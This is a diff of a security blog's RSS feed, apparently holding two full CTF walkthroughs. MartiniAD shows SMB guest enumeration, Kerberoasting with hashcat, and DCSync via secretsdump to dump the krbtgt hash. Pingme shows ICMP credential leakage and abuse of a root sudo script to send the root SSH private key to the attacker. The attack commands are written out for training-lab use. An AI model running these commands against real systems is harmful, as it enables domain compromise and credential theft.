@@ -1,77 +1,229 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Credential-Disclosure on Null Blog</title>
     <link>https://nvru.github.io/tags/credential-disclosure/</link>
     <description>Recent content in Credential-Disclosure on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sat, 22 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/credential-disclosure/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sat, 22 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/credential-disclosure/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>MartiniAD - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/martiniad/</link>
       <pubDate>Sat, 22 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/martiniad/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; Windows&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.84.4&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.1.179.33&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the Active Directory environment, identify exposed credentials, perform Kerberoasting to recover a service account password, and obtain the &lt;code&gt;krbtgt&lt;/code&gt; NT hash.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;p&gt;The initial scan revealed a typical Active Directory Domain Controller.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;53/tcp    open  domain
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;88/tcp    open  kerberos-sec
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;389/tcp   open  ldap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;464/tcp   open  kpasswd5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;593/tcp   open  http-rpc-epmap
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;636/tcp   open  ldapssl
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3268/tcp  open  globalcatLDAP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3269/tcp  open  globalcatLDAPssl
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp  open  ms-wbt-server
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  wsman
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;9389/tcp  open  adws
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan also revealed the domain name:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the MartiniAD machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Attacker IP:</strong> <code>10.200.84.4</code></li>
+<li><strong>Target IP:</strong> <code>10.1.179.33</code></li>
+</ul>
+<p>The objective was to enumerate the Active Directory environment, identify exposed credentials, perform Kerberoasting to recover a service account password, and obtain the <code>krbtgt</code> NT hash.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<p>The initial scan revealed a typical Active Directory Domain Controller.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>53/tcp    open  domain
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5
+</span></span><span style="display:flex;"><span>593/tcp   open  http-rpc-epmap
+</span></span><span style="display:flex;"><span>636/tcp   open  ldapssl
+</span></span><span style="display:flex;"><span>3268/tcp  open  globalcatLDAP
+</span></span><span style="display:flex;"><span>3269/tcp  open  globalcatLDAPssl
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server
+</span></span><span style="display:flex;"><span>5985/tcp  open  wsman
+</span></span><span style="display:flex;"><span>9389/tcp  open  adws
+</span></span></code></pre></div><p>The scan also revealed the domain name:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DC01.DRY.MARTINI.BARS
+</span></span></code></pre></div><p>To simplify name resolution, I added the domain to <code>/etc/hosts</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#34;10.1.140.107 DRY.MARTINI.BARS&#34;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><hr>
+<h3 id="smb-enumeration">SMB Enumeration</h3>
+<p>I first tested SMB using anonymous credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p>An unusual share named <strong>notes</strong> was visible, although anonymous users did not have access to it.</p>
+<p><img alt="Anonymous SMB Enumeration" loading="lazy" src="/images/hsm/martiniad/nxc_null.png"></p>
+<p>Since Windows environments commonly expose the Guest account, I tested it next.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p>The Guest account authenticated successfully and had read/write access to the <strong>notes</strong> share, along with read access to the <code>IPC$</code> share.</p>
+<p><img alt="Guest SMB Enumeration" loading="lazy" src="/images/hsm/martiniad/nxc_guest.png"></p>
+<p>Because the Guest account could access <code>IPC$</code>, I enumerated the domain users.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --rid
+</span></span></code></pre></div><p><img alt="RID Enumeration" loading="lazy" src="/images/hsm/martiniad/found_users.png"></p>
+<p>The following accounts were discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Administrator
+</span></span><span style="display:flex;"><span>Guest
+</span></span><span style="display:flex;"><span>krbtgt
+</span></span><span style="display:flex;"><span>DC01$
+</span></span><span style="display:flex;"><span>mprice
+</span></span><span style="display:flex;"><span>athena.t0
+</span></span><span style="display:flex;"><span>ATHENA_SVC
+</span></span></code></pre></div><hr>
+<h3 id="credential-discovery">Credential Discovery</h3>
+<p>Using the Guest account, I connected to the <code>notes</code> share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient <span style="color:#ae81ff">\\\\</span>DRY.MARTINI.BARS<span style="color:#ae81ff">\\</span>notes -U guest
+</span></span></code></pre></div><p>Inside the share I found a file named <code>notes.txt</code>.</p>
+<p><img alt="notes.txt" loading="lazy" src="/images/hsm/martiniad/found_notes_txt.png"></p>
+<p>After downloading and reading the file, it contained credentials for the <code>mprice</code> account.</p>
+<p><img alt="Credentials in notes.txt" loading="lazy" src="/images/hsm/martiniad/cat_notes.png"></p>
+<p>I verified the credentials against SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u mprice -p <span style="color:#e6db74">&#39;*martini*&#39;</span> --shares
+</span></span></code></pre></div><p>The login was successful.</p>
+<p><img alt="Successful Login" loading="lazy" src="/images/hsm/martiniad/nxc_mprice.png"></p>
+<hr>
+<h2 id="credential-access">Credential Access</h2>
+<h3 id="kerberoasting">Kerberoasting</h3>
+<p>Although the <code>mprice</code> account was low privileged, it was sufficient to continue enumerating Active Directory.</p>
+<p>The <code>ATHENA_SVC</code> account appeared to be a service account, making it a suitable Kerberoasting target.</p>
+<p>I requested the available Service Principal Names (SPNs).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>GetUserSPNs.py -dc-ip 10.1.140.107 DRY.MARTINI.BARS/mprice:<span style="color:#e6db74">&#39;*martini*&#39;</span> -outputfile misc/ker.krb
+</span></span></code></pre></div><p>The Kerberos service ticket was then cracked with Hashcat.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hashcat -m <span style="color:#ae81ff">13100</span> -a <span style="color:#ae81ff">0</span> misc/ker.krb /opt/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+</span></span></code></pre></div><p>The recovered password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>1dirtymartini
+</span></span></code></pre></div><p>To verify the credentials, I authenticated using NetExec.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.1.140.107 -u athena.t0 -p <span style="color:#e6db74">&#39;1dirtymartini&#39;</span> --shares
+</span></span></code></pre></div><p>The output confirmed that <code>athena.t0</code> had administrative privileges on the domain.</p>
+<hr>
+<h2 id="domain-compromise">Domain Compromise</h2>
+<h3 id="dcsync">DCSync</h3>
+<p>With Domain Administrator credentials available, I could perform a DCSync attack to retrieve password hashes from Active Directory.</p>
+<p>To dump every account:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>secretsdump.py <span style="color:#e6db74">&#39;athena.t0:1dirtymartini@DC01.DRY.MARTINI.BARS&#39;</span>
+</span></span></code></pre></div><p>Since the objective was only to obtain the <code>krbtgt</code> hash, I limited the dump to that account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>secretsdump.py -just-dc-user krbtgt <span style="color:#e6db74">&#39;athena.t0:1dirtymartini@DC01.DRY.MARTINI.BARS&#39;</span>
+</span></span></code></pre></div><p><img alt="KRBTGT Hash" loading="lazy" src="/images/hsm/martiniad/krbtgt_hash.png"></p>
+<p>The command successfully returned the NT hash for the <code>krbtgt</code> account.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mprice:*martini*
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>athena.t0:1dirtymartini
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>krbtgt:22ebc290e67668629c8d0812662a9c51
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Pingme - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/pingme/</link>
       <pubDate>Sat, 11 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/pingme/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.21&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials leaked through ICMP packets, and escalate privileges by abusing a root-owned script that allowed arbitrary file transmission over ICMP.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/pingme/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.21 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and HTTP were exposed. Since SSH did not provide an entry point yet, I started with web enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Pingme machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.21</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by recovering credentials leaked through ICMP packets, and escalate privileges by abusing a root-owned script that allowed arbitrary file transmission over ICMP.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/pingme/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.21 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5 (protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux
+</span></span></code></pre></div><p>Only SSH and HTTP were exposed. Since SSH did not provide an entry point yet, I started with web enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to port <strong>80</strong> revealed a very simple web page that immediately pinged my machine. There was no input field or any functionality to interact with; it simply displayed the ping output.</p>
+<p><img alt="Ping page" loading="lazy" src="/images/hmv/pingme/http.png"></p>
+<p>The page source also didn&rsquo;t reveal anything useful, so I moved on to inspecting the network traffic.</p>
+<p>To verify what was happening, I captured the ICMP traffic on my machine using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tcpdump -ni any <span style="color:#e6db74">&#34;icmp[0] == 8&#34;</span>
+</span></span></code></pre></div><p>The web application was indeed sending ICMP Echo Requests to my machine.</p>
+<p>Since the application communicated through ICMP, I focused on inspecting the packet payload rather than the HTTP response.</p>
+<hr>
+<h3 id="capturing-icmp-packets">Capturing ICMP Packets</h3>
+<p>While inspecting the captured packets, I noticed that the ICMP payload contained more than just the standard ping data. The application was leaking information inside the packet payload.</p>
+<p>The first packets revealed the username:</p>
+<p><img alt="ICMP username" loading="lazy" src="/images/hmv/pingme/user_icmp.png"></p>
+<p>Subsequent packets revealed the password:</p>
+<p><img alt="ICMP password" loading="lazy" src="/images/hmv/pingme/passwd_icmp.png"></p>
+<p>Recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: pinger
+</span></span><span style="display:flex;"><span>Password: P!ngM3
+</span></span></code></pre></div><p>Since SSH was the only other exposed service, I used the recovered credentials to authenticate successfully.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="pinger--root">pinger → root</h3>
+<p>After logging in, I checked the home directory. Besides the user flag, nothing particularly interesting was present.</p>
+<p>The next step was checking sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/pingme/sudo_perm.png"></p>
+<p>The <code>pinger</code> user could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/sbin/sendfileping
+</span></span></code></pre></div><p>as <strong>root</strong> without supplying a password.</p>
+<p>I first checked whether the script itself was writable, but it wasn&rsquo;t.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -l /usr/local/sbin/sendfileping
+</span></span></code></pre></div><p><img alt="Script permissions" loading="lazy" src="/images/hmv/pingme/src_perm.png"></p>
+<p>Inspecting the file showed that it was a Bash script accepting two arguments:</p>
+<ul>
+<li>Destination IP</li>
+<li>File to transmit</li>
+</ul>
+<p><img alt="Script Code" loading="lazy" src="/images/hmv/pingme/src_send.png"></p>
+<p>Since the script could read arbitrary files as root, I used it to send <code>/root/.ssh/id_rsa</code> to my machine. The file was transmitted through ICMP packets, which I captured and reconstructed.</p>
+<p>On my machine, I captured and reconstructed the transmitted packets using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tshark -i vboxnet0 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-f <span style="color:#e6db74">&#34;src 10.10.10.21 and icmp&#34;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-c <span style="color:#ae81ff">2602</span> -x |
+</span></span><span style="display:flex;"><span>grep <span style="color:#e6db74">&#34;^0060&#34;</span> |
+</span></span><span style="display:flex;"><span>awk <span style="color:#e6db74">&#39;{print $NF}&#39;</span> |
+</span></span><span style="display:flex;"><span>cut -c2 |
+</span></span><span style="display:flex;"><span>xargs |
+</span></span><span style="display:flex;"><span>sed <span style="color:#e6db74">&#34;s/ //g&#34;</span> |
+</span></span><span style="display:flex;"><span>sed <span style="color:#e6db74">&#34;s/\./\n/g&#34;</span> |
+</span></span><span style="display:flex;"><span>tee root_rsa
+</span></span></code></pre></div><p>Command breakdown:</p>
+<ul>
+<li><code>-i vboxnet0</code> captures traffic on the VirtualBox Host-Only interface.</li>
+<li><code>-f</code> limits the capture to ICMP packets from the target.</li>
+<li><code>-c 2602</code> captures enough packets to reconstruct the transmitted file.</li>
+<li><code>-x</code> prints packet contents in hexadecimal and ASCII format.</li>
+<li><code>grep</code> and <code>awk</code> extract the relevant ASCII data from each packet.</li>
+<li><code>xargs</code> joins everything into one line.</li>
+<li>The first <code>sed</code> removes spaces.</li>
+<li>The second <code>sed</code> restores the original line structure by replacing <code>.</code> characters with newlines.</li>
+<li><code>tee</code> saves the recovered key.</li>
+</ul>
+<p>The reconstructed key looked like:</p>
+<p><img alt="Recovered root key" loading="lazy" src="/images/hmv/pingme/root_rsa.png"></p>
+<p>The reconstructed key required one final manual adjustment. The header and footer appeared as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-----BEGIN0OPENSSH0PRIVATE0KEY-----
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>-----END0OPENSSH0PRIVATE0KEY-----
+</span></span></code></pre></div><p>Replace the <code>0</code> characters with spaces:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>-----BEGIN OPENSSH PRIVATE KEY-----
+</span></span><span style="display:flex;"><span>...
+</span></span><span style="display:flex;"><span>-----END OPENSSH PRIVATE KEY-----
+</span></span></code></pre></div><p>After fixing the key, I changed its permissions and authenticated as root:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> root_rsa
+</span></span><span style="display:flex;"><span>ssh -i root_rsa root@10.10.10.21
+</span></span></code></pre></div><p><img alt="Root shell" loading="lazy" src="/images/hmv/pingme/ssh_root.png"></p>
+<p>The same technique can also be used to retrieve the root flag directly. Instead of supplying <code>/root/.ssh/id_rsa</code>, <code>/root/root.txt</code> can be provided as the file argument and reconstructed from the captured ICMP traffic.</p>
+<p><img alt="Root flag extraction" loading="lazy" src="/images/hmv/pingme/root_flag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>pinger:P!ngM3
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{ICMPisSafe}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{ICMPcanBeAbused}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
